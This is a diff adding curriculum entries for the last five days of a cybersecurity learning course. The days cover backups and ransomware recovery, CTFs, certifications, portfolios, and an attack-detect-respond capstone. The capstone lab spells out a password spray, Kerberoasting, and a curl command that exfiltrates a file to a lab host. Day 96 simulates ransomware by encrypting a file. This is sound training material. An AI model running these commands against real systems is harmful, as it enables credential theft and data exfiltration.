@@ -1,0 +1,488 @@
+- day: 96
+  title: Backups, Resilience and Ransomware Defense
+  hook: Ransomware gangs go after backups first. Learn the backup strategies, immutability and recovery testing that let a company say no to a ransom — and bring Phase 8 to a close.
+  level: Intermediate
+  time: 90 min
+  lab: Linux VM with restic, an S3-compatible bucket with object lock
+  goals:
+    - Apply the 3-2-1-1-0 backup rule
+    - Explain immutable and air-gapped backups
+    - Design recovery objectives — RPO and RTO
+    - Build encrypted, versioned backups with restic
+    - Test restores and plan ransomware recovery
+  why:
+    - Backups are targeted | Attackers routinely delete shadow copies and backup catalogues before encrypting.
+    - Recovery beats ransom | Organisations with tested, isolated backups recover without paying.
+    - Resilience is regulated | The EU’s DORA and RBI and SEBI cyber resilience rules in India expect tested recovery.
+  concepts:
+    - type: cards
+      eyebrow: The rule
+      title: The 3-2-1-1-0 backup rule
+      cards:
+        - "3 copies | Production plus two backups."
+        - "2 media | Different storage types or platforms."
+        - "1 offsite | A copy in another location or cloud region."
+        - "1 immutable | Object lock, WORM or offline — attackers can’t delete it."
+        - "0 errors | Verified by regular automated restore tests."
+    - type: compare
+      eyebrow: Objectives
+      title: RPO versus RTO
+      labels: [RPO — recovery point objective, RTO — recovery time objective]
+      left:
+        - How much data can we afford to lose?
+        - Drives backup frequency
+        - Example — 15 minutes for payments, 24 hours for file shares
+        - Measured in time before the incident
+      right:
+        - How long can we be down?
+        - Drives recovery method and capacity
+        - Example — 1 hour for core banking, 3 days for HR tools
+        - Measured in time after the incident
+    - type: steps
+      eyebrow: Ransomware playbook
+      title: Recovering from ransomware without paying
+      steps:
+        - Contain | Isolate infected systems and backup infrastructure
+        - Assess | Which backups are clean? When did the intrusion start?
+        - Rebuild identity | Reset AD and cloud admin credentials first
+        - Restore | Clean images, then data from known-good points
+        - Monitor | Watch closely for reinfection
+  labs:
+    - title: Encrypted, versioned backups with restic
+      goal: restic encrypts and deduplicates every backup.
+      code: |
+        sudo apt install -y restic
+        export RESTIC_REPOSITORY=/backup/repo RESTIC_PASSWORD_FILE=~/.restic-pass
+        restic init
+        restic backup /etc /home --exclude-caches
+        restic snapshots
+        restic check --read-data-subset=10%
+    - title: Immutable copies with object lock
+      goal: Write backups to a bucket where they can’t be deleted for 30 days.
+      code: |
+        aws s3api create-bucket --bucket nullroute-lab-backups --object-lock-enabled-for-bucket --region ap-south-1 --create-bucket-configuration LocationConstraint=ap-south-1
+        aws s3api put-object-lock-configuration --bucket nullroute-lab-backups --object-lock-configuration '{"ObjectLockEnabled":"Enabled","Rule":{"DefaultRetention":{"Mode":"COMPLIANCE","Days":30}}}'
+        restic -r s3:s3.ap-south-1.amazonaws.com/nullroute-lab-backups init
+    - title: Test the restore
+      goal: A backup you haven’t restored is a hope, not a plan.
+      code: |
+        restic restore latest --target /tmp/restore-test --include /etc/ssh
+        diff -r /etc/ssh /tmp/restore-test/etc/ssh && echo "Restore verified"
+        # Simulate ransomware — encrypt a test folder, then recover it
+        mkdir ~/docs && echo "important" > ~/docs/a.txt && restic backup ~/docs
+        openssl enc -aes-256-cbc -pbkdf2 -pass pass:x -in ~/docs/a.txt -out ~/docs/a.txt.locked && rm ~/docs/a.txt
+        restic restore latest --target / --include ~/docs
+  do:
+    - Keep at least one immutable or offline copy
+    - Use separate credentials for backup systems
+    - Test restores on a schedule
+    - Define RPO and RTO with the business
+  avoid:
+    - Backups joined to the same domain as production
+    - Untested backups
+    - Backup admin accounts without MFA
+    - Assuming cloud storage is automatically backed up
+  cheat:
+    - restic init / backup / snapshots ~~ Encrypted backups
+    - restic restore latest --target DIR ~~ Restore the newest snapshot
+    - restic check ~~ Verify repository integrity
+    - s3api put-object-lock-configuration ~~ Make S3 backups immutable
+    - vssadmin list shadows ~~ Windows shadow copies (attackers delete these)
+  quiz:
+    - What does the extra 1 in 3-2-1-1-0 stand for? | One immutable or offline copy that attackers can’t modify or delete.
+    - What is the difference between RPO and RTO? | RPO is how much data you can lose; RTO is how long you can be down.
+    - Why rebuild identity before restoring data? | Attackers often still hold admin credentials and would simply reinfect restored systems.
+  challenge: Build a backup plan for a small business — systems, RPO, RTO, tools, immutable copy and a quarterly restore test — then run one test.
+  deliver: The plan and restore-test evidence in days/day-096. Phase 8 complete!
+
+- day: 97
+  title: CTFs — How to Play and Write Great Write-ups
+  hook: Welcome to the final phase. Capture the Flag competitions turn everything you learned into fast, fun practice — and write-ups turn your practice into a portfolio.
+  level: All levels
+  time: 120 min
+  lab: picoCTF, TryHackMe, Hack The Box, CTFtime
+  goals:
+    - Understand CTF formats — jeopardy and attack-defense
+    - Know the main categories and tools for each
+    - Use a repeatable approach to unfamiliar challenges
+    - Join a team and an upcoming CTF on CTFtime
+    - Write clear, useful write-ups
+  why:
+    - Deliberate practice | CTFs compress months of real-world skills into weekend challenges.
+    - Hiring signal | Recruiters notice CTF rankings and strong public write-ups.
+    - Community | Teams and Discord servers are where many people find mentors and jobs.
+  concepts:
+    - type: table
+      eyebrow: Categories
+      title: CTF categories and where you learned them
+      head: [Category, What you do, Days to revise]
+      widths: [2.4, 6.0, 3.73]
+      rows:
+        - Web | Exploit web apps — SQLi, XSS, SSRF, logic bugs | 44–50
+        - Crypto | Break weak or misused cryptography | 32–34
+        - Forensics | Analyse pcaps, disk and memory images | 25, 69, 70
+        - Reverse engineering | Understand binaries to find the flag | 93
+        - Pwn | Exploit memory corruption for a shell | 94
+        - OSINT | Find information from public sources | 52
+        - Misc | Encoding puzzles, scripting, steganography | 9, 86
+    - type: steps
+      eyebrow: Method
+      title: How to approach any challenge
+      steps:
+        - Read | Title, description and points are hints
+        - Recon | file, strings, exiftool, binwalk, view source
+        - Hypothesise | Which technique fits?
+        - Try small | Test one idea at a time
+        - Timebox | Stuck 45 minutes? Switch or ask for a hint
+        - Write up | Even unsolved — note what you tried
+    - type: cards
+      eyebrow: Where to play
+      title: Platforms for every level
+      cards:
+        - picoCTF | Beginner-friendly and always available.
+        - TryHackMe | Guided rooms and learning paths.
+        - Hack The Box | Machines, challenges, Sherlocks for blue team.
+        - CTFtime.org | Calendar and rankings for live CTFs worldwide.
+        - OverTheWire | Classic wargames — Bandit for Linux basics.
+        - Indian CTFs | Events from InCTF, BITSCTF, college teams and CTF clubs.
+  labs:
+    - title: Warm up with OverTheWire Bandit
+      goal: Linux skills from Phase 1 under pressure.
+      code: |
+        ssh bandit0@bandit.labs.overthewire.org -p 2220
+        | bandit0@bandit:~$ cat readme
+        # Each level’s password logs you into the next — go as far as you can
+    - title: A CTF triage toolkit
+      goal: The first commands to run on any unknown file.
+      code: |
+        file chall.bin && exiftool chall.bin | head
+        strings -n 6 chall.bin | grep -iE "flag|ctf|picoCTF\{" | head
+        binwalk -e chall.bin
+        # Decode common encodings quickly
+        echo 'cGljb0NURnt0ZXN0fQ==' | base64 -d; echo
+        > picoCTF{test}
+    - title: Write-up template
+      goal: Publish on GitHub or a blog after the event ends.
+      shell: none
+      code: |
+        | # Challenge name — Category — Points
+        | ## Summary       one paragraph: what it was and the key trick
+        | ## Recon         what you looked at first and what you noticed
+        | ## Solution      numbered steps with commands and screenshots
+        | ## What I learned  the technique, and how it applies to real systems
+        | ## References    tools and articles that helped
+  do:
+    - Play with a team and share knowledge
+    - Read others’ write-ups after every CTF
+    - Publish your own write-ups once events end
+    - Track the techniques you keep struggling with
+  avoid:
+    - Sharing flags or solutions during a live event
+    - Attacking CTF infrastructure outside the rules
+    - Burning out on 48-hour marathons every weekend
+    - Only playing categories you already know
+  cheat:
+    - file / strings / exiftool / binwalk ~~ First look at any file
+    - CyberChef ~~ Decode and transform data in the browser
+    - ctftime.org ~~ Upcoming CTF calendar
+    - overthewire.org/wargames/bandit ~~ Linux wargame
+  quiz:
+    - What is a jeopardy-style CTF? | Independent challenges in categories, each worth points for submitting a flag.
+    - Why write up challenges you didn’t solve? | It records your thinking and makes the lesson stick after reading the official solution.
+    - When can you publish a write-up? | After the event ends, following the organisers’ rules.
+  challenge: Play one live CTF from CTFtime this week (solo or with a team) and publish at least two write-ups.
+  deliver: Links to your write-ups in days/day-097.
+
+- day: 98
+  title: Certifications Roadmap 2027
+  hook: Certifications open doors — the right ones, in the right order. Here’s a practical certification roadmap for 2027 by career path, from first cert to expert.
+  level: All levels
+  time: 60 min
+  lab: Planning and research
+  goals:
+    - Choose certifications that match your target role
+    - Understand entry, intermediate and advanced options
+    - Compare practical exams with multiple-choice exams
+    - Build a 12-month certification and study plan
+    - Avoid common certification mistakes
+  why:
+    - HR filters use them | Many job postings and government roles list specific certifications.
+    - Structured learning | A good exam syllabus fills gaps in self-taught knowledge.
+    - Practical exams prove skills | Hands-on exams like OSCP and CPTS are respected because you must actually hack.
+  concepts:
+    - type: table
+      eyebrow: By path
+      title: Certification paths for 2027
+      head: [Path, Start, Next, Advanced]
+      widths: [2.2, 3.2, 3.4, 3.33]
+      rows:
+        - Foundations | ISC2 CC, CompTIA Security+ | Network+, Linux+ | —
+        - SOC / blue team | Security+, BTL1 | CySA+, Microsoft SC-200 | GCIH, GCFA
+        - Pentest | eJPT, PNPT | OSCP+, HTB CPTS | OSEP, CRTO
+        - Cloud security | AWS / Azure fundamentals | AZ-500, AWS Security Specialty | CCSP, CKS
+        - AppSec / DevSecOps | CompTIA PenTest+ or eWPT | Burp Suite Certified Practitioner | OSWE
+        - GRC / leadership | ISO 27001 Lead Implementer | CISA, CISM | CISSP
+    - type: compare
+      eyebrow: Exam styles
+      title: Practical versus multiple-choice exams
+      labels: [Practical (hands-on), Multiple-choice]
+      left:
+        - Hack or defend real lab environments
+        - OSCP+, CPTS, PNPT, BTL1, CKS
+        - Strong signal of skill to technical interviewers
+        - Harder to cram — needs real practice
+      right:
+        - Test breadth of knowledge
+        - Security+, CISSP, CISM, AZ-500
+        - Often required by HR and government contracts
+        - Pair with labs and projects to prove depth
+    - type: points
+      eyebrow: Strategy
+      title: A smart certification strategy
+      points:
+        - Pick the role first, then the certifications it really needs
+        - One certification at a time, with a booked exam date
+        - Use free options first — ISC2 CC, Microsoft fundamentals vouchers at events, vendor free tiers
+        - Pair every certification with a public project or write-up
+        - Check employer-sponsored training and exam vouchers before paying yourself
+      key: Certifications get you the interview; skills, projects and how you explain them get you the job.
+  labs:
+    - title: Build your 12-month plan
+      goal: Fill this in for your own target role.
+      shell: none
+      code: |
+        | Target role:        Cloud Security Engineer
+        | Months 1–3:         AZ-900 or AWS Cloud Practitioner + Days 75–79 labs
+        | Months 4–6:         AWS Security Specialty or AZ-500 + Prowler write-up
+        | Months 7–9:         CKS + Kubernetes hardening project (Day 81)
+        | Months 10–12:       Portfolio, interviews, and a stretch goal such as CCSP
+        | Weekly budget:      8 hours study, 2 hours labs, 1 hour writing
+    - title: Track progress in your journal
+      goal: Keep your plan in Git so you can see progress over the year.
+      code: |
+        cd ~/100-days-of-cyber
+        cat > certs.md << 'EOF'
+        | | Cert | Target date | Status | Evidence |
+        | |------|-------------|--------|----------|
+        | | Security+ | 2027-04 | studying | notes/secplus/ |
+        | EOF
+        git add certs.md && git commit -m "Certification plan 2027" && git push
+  do:
+    - Choose certifications for a specific role
+    - Book the exam to create a deadline
+    - Use official objectives as your checklist
+    - Keep certifications current with CPE credits
+  avoid:
+    - Collecting random certifications with no direction
+    - Brain dumps — they’re unethical and void certifications
+    - Skipping hands-on practice for theory-only study
+    - Paying for advanced exams before you have the foundations
+  cheat:
+    - ISC2 CC ~~ Free entry-level certification exam and training
+    - CompTIA Security+ ~~ Widely recognised baseline
+    - OSCP+ / HTB CPTS ~~ Respected practical pentest exams
+    - SC-200 / BTL1 ~~ SOC analyst certifications
+    - AZ-500 / AWS Security Specialty / CKS ~~ Cloud and Kubernetes security
+    - CISSP / CISM ~~ Leadership and management
+  quiz:
+    - Why are practical exams valued by technical hiring managers? | They prove you can actually perform the work, not just recall facts.
+    - Which certification is a free entry-level option from ISC2? | Certified in Cybersecurity (CC).
+    - What should you choose first — the certification or the role? | The role; then pick the certifications that role actually asks for.
+  challenge: Pick your target role, research 10 real job postings for it, list the certifications they mention and build your 12-month plan.
+  deliver: The job-posting analysis and plan in days/day-098.
+
+- day: 99
+  title: Portfolio, Resume and Interview Prep
+  hook: You’ve done 98 days of real work — now make it visible. Build a portfolio, write a resume that passes filters and prepare for the interview questions security teams actually ask.
+  level: All levels
+  time: 120 min
+  lab: GitHub, LinkedIn, your journal from Day 1
+  goals:
+    - Turn your 100-day journal into a portfolio
+    - Write a one-page security resume with measurable results
+    - Optimise LinkedIn and GitHub for recruiters
+    - Prepare technical and scenario interview answers
+    - Practise the STAR method for behavioural questions
+  why:
+    - Proof beats claims | A GitHub repo with labs, scripts and write-ups shows real skill.
+    - Filters come first | Applicant tracking systems scan resumes for the right keywords.
+    - Interviews test thinking | Scenario questions check how you reason, not just what you know.
+  concepts:
+    - type: cards
+      eyebrow: Portfolio
+      title: What a strong security portfolio contains
+      cards:
+        - Home lab write-up | Your Day 2 lab with diagrams and what you built on it.
+        - Detection rules | Sigma and Suricata rules with tests (Days 63–64).
+        - Tools | Python and PowerShell tools with READMEs (Days 86–87).
+        - Reports | Sanitised pentest and incident reports (Days 59 and 68).
+        - CTF write-ups | Clear, well-structured solutions (Day 97).
+        - Content | Blog posts or videos explaining what you learned.
+    - type: compare
+      eyebrow: Resume
+      title: Weak versus strong resume lines
+      labels: [Weak, Strong]
+      left:
+        - Responsible for security monitoring
+        - Knowledge of SIEM tools
+        - Did vulnerability scanning
+        - Familiar with cloud
+      right:
+        - Triaged 40+ alerts a day in Wazuh; cut false positives 35% by tuning 12 rules
+        - Built Sigma rules for 8 ATT&CK techniques, tested with Atomic Red Team
+        - Scanned 120 hosts; drove patching of 15 KEV-listed CVEs within SLA
+        - Hardened an AWS lab to a Prowler pass rate above 90%
+    - type: table
+      eyebrow: Interviews
+      title: Questions you should be ready for
+      head: [Type, Example question]
+      widths: [2.8, 9.33]
+      rows:
+        - Fundamentals | What happens when you type a URL into a browser and press Enter?
+        - Networking | How does a TCP handshake work, and how does a SYN scan abuse it?
+        - Scenario | A user reports a strange pop-up and slow PC. Walk me through your investigation.
+        - Cloud | An S3 bucket is found public. What do you do in the first hour?
+        - Behavioural | Tell me about a time you made a mistake and how you handled it.
+        - Your work | Walk me through a project on your GitHub.
+  labs:
+    - title: Turn your journal into a portfolio
+      goal: Add a clean README that links your best work.
+      code: |
+        cd ~/100-days-of-cyber
+        cat > PORTFOLIO.md << 'EOF'
+        | # My Security Portfolio — 100 Days of Cybersecurity 2027
+        | ## Highlights
+        | - Home SOC lab — Wazuh, Suricata, Sysmon → days/day-062
+        | - AD attack and defense lab → days/day-057
+        | - Pentest report sample → days/day-059/report.pdf
+        | ## Tools I built
+        | - log-triage CLI (Python) → tools/log-triage
+        | EOF
+        git add . && git commit -m "Portfolio" && git push
+    - title: Practise a STAR answer
+      goal: Situation, Task, Action, Result — out loud, under two minutes.
+      shell: none
+      code: |
+        | Situation  During my lab project, Wazuh flooded me with 500 alerts a day.
+        | Task       I needed signal I could actually investigate.
+        | Action     I grouped alerts by rule, tuned 12 noisy rules and wrote 3 Sigma rules for real attacks.
+        | Result     Alerts dropped to about 40 a day and every simulated attack was still detected.
+  do:
+    - Quantify results on your resume
+    - Pin your best repos on GitHub
+    - Prepare stories for every project on your resume
+    - Practise mock interviews with friends or online communities
+  avoid:
+    - Listing tools you’ve never used
+    - Multi-page resumes for entry roles
+    - Publishing anything with real company data
+    - Answering scenario questions without asking clarifying questions
+  cheat:
+    - STAR ~~ Situation, Task, Action, Result
+    - Action verb + metric + tool ~~ Strong resume bullet formula
+    - Pinned repos + README ~~ GitHub as a portfolio
+    - Ask clarifying questions ~~ First step in any scenario answer
+  quiz:
+    - What makes a resume line strong? | A concrete action, a measurable result and the tools used.
+    - What is the STAR method? | Situation, Task, Action, Result — a structure for behavioural answers.
+    - What should you do first in a scenario question? | Ask clarifying questions and state your assumptions.
+  challenge: Publish your portfolio README, rewrite your resume with five quantified bullets, and record yourself answering three interview questions.
+  deliver: Portfolio link, resume (no personal phone number in public) and self-review notes in days/day-099.
+
+- day: 100
+  title: Capstone — Attack, Detect, Respond and What Comes Next
+  hook: Day 100. One final lab brings everything together — you attack your own environment, detect it, respond to it and write it up. Then we plan what comes after the challenge.
+  level: All levels
+  time: 3–4 hours
+  lab: Your full home lab — Kali, AD, Linux, Wazuh, Suricata
+  goals:
+    - Run a full attack chain against your own lab
+    - Detect each stage with the tools you built
+    - Respond, contain and recover using your playbooks
+    - Write a combined red-and-blue capstone report
+    - Plan your next 100 days
+  why:
+    - Proof of skill | A capstone that shows attack, detection and response is a standout portfolio piece.
+    - Connects the dots | Real incidents cross every phase of this challenge.
+    - Learning never stops | The field changes every year — a plan keeps you growing.
+  concepts:
+    - type: steps
+      eyebrow: Capstone scenario
+      title: The capstone attack chain
+      steps:
+        - Initial access | Phishing doc or weak password on an exposed service
+        - Execution | PowerShell or a reverse shell
+        - Privilege escalation | Linux or Windows privesc from Days 55–56
+        - Lateral movement | Kerberoast and pass-the-hash in AD (Day 57)
+        - Persistence | Scheduled task or systemd service (Day 58)
+        - Impact | Simulated data theft — a test file to your Kali box
+    - type: table
+      eyebrow: Blue team
+      title: What should detect each stage
+      head: [Stage, Detection source, Day]
+      widths: [3.0, 6.6, 2.53]
+      rows:
+        - Initial access | Wazuh auth failures, Suricata alerts | 62, 64
+        - Execution | Sysmon event 1 and Sigma rules | 12, 63
+        - Privilege escalation | auditd, Windows 4672 and 4688 | 56, 61
+        - Lateral movement | 4769 RC4 tickets, 4624 type 3 | 57
+        - Persistence | 4698, 7045, file integrity monitoring | 58
+        - Exfiltration | Zeek or Suricata flows, DNS anomalies | 25, 64
+    - type: cards
+      eyebrow: What’s next
+      title: Your next 100 days
+      cards:
+        - Specialise | Pick one path from Day 98 and go deep.
+        - Certify | Book one exam with a date.
+        - Build | One real project a month — tool, lab or detection pack.
+        - Share | Teach — blog, YouTube, meetups. Teaching cements learning.
+        - Community | Join null, OWASP chapters, BSides and CTF teams.
+        - Apply | Start applying before you feel ready — you are closer than you think.
+  labs:
+    - title: Run the attack — red team
+      goal: Only against your own lab. Record every command with timestamps.
+      code: |
+        script -a -t 2>capstone.timing capstone-red.log
+        nmap -sV -p- 10.10.10.0/24 -oA capstone/recon
+        nxc smb 10.10.10.0/24 -u users.txt -p 'Winter2027!' --continue-on-success
+        impacket-GetUserSPNs lab.local/alice:'...' -dc-ip 10.10.10.20 -request -outputfile capstone/kerb.txt
+        # ... privilege escalation, persistence, exfiltrate a test file
+        curl -s -X POST --data-binary @/tmp/test-secret.txt http://10.10.10.4:8000/upload
+    - title: Detect and respond — blue team
+      goal: Now switch hats — find every stage in your SIEM without looking at the red log.
+      shell: none
+      code: |
+        | 1. Wazuh: authentication_failed spikes → which source IP and which accounts?
+        | 2. Sysmon EID 1: suspicious parent-child pairs and encoded commands
+        | 3. Security 4769 with RC4 → which SPNs were requested, by whom?
+        | 4. 4698 / 7045 / FIM: what persistence was created?
+        | 5. Suricata / Zeek: outbound POST to 10.10.10.4 — data exfiltration
+        | Contain → eradicate → recover → lessons learned (Day 68 playbook)
+    - title: Publish the capstone
+      goal: Your final, portfolio-grade deliverable.
+      code: |
+        mkdir -p ~/100-days-of-cyber/days/day-100/{red,blue,report}
+        cp capstone-red.log capstone/* ~/100-days-of-cyber/days/day-100/red/
+        pandoc capstone-report.md -o ~/100-days-of-cyber/days/day-100/report/capstone.pdf
+        cd ~/100-days-of-cyber && git add . && git commit -m "Day 100: capstone complete" && git push
+  do:
+    - Write the report for two audiences — technical and executive
+    - Map every stage to ATT&CK and to a detection
+    - Be honest about what you missed and why
+    - Celebrate — you finished 100 days
+  avoid:
+    - Running the capstone anywhere but your own lab
+    - Hiding the detections that failed
+    - Stopping now — momentum is everything
+    - Comparing your journey with anyone else’s
+  cheat:
+    - script -a FILE ~~ Record your red-team session
+    - ATT&CK Navigator ~~ Visualise red coverage and blue detections
+    - pandoc REPORT.md -o REPORT.pdf ~~ Publish the report
+    - git push ~~ Ship it
+  quiz:
+    - Why combine red and blue in one capstone? | It shows you understand both how attacks happen and how to detect and stop them.
+    - What should you do with stages you failed to detect? | Document them as gaps and write new detections — that’s the most valuable part.
+    - What’s the best next step after the challenge? | Specialise in one path, book a certification and keep building and sharing projects.
+  challenge: Complete the capstone end to end, publish the report, and post your 100-day journey with your top three lessons.
+  deliver: The capstone report in days/day-100 and a public post. Congratulations — 100 days complete!
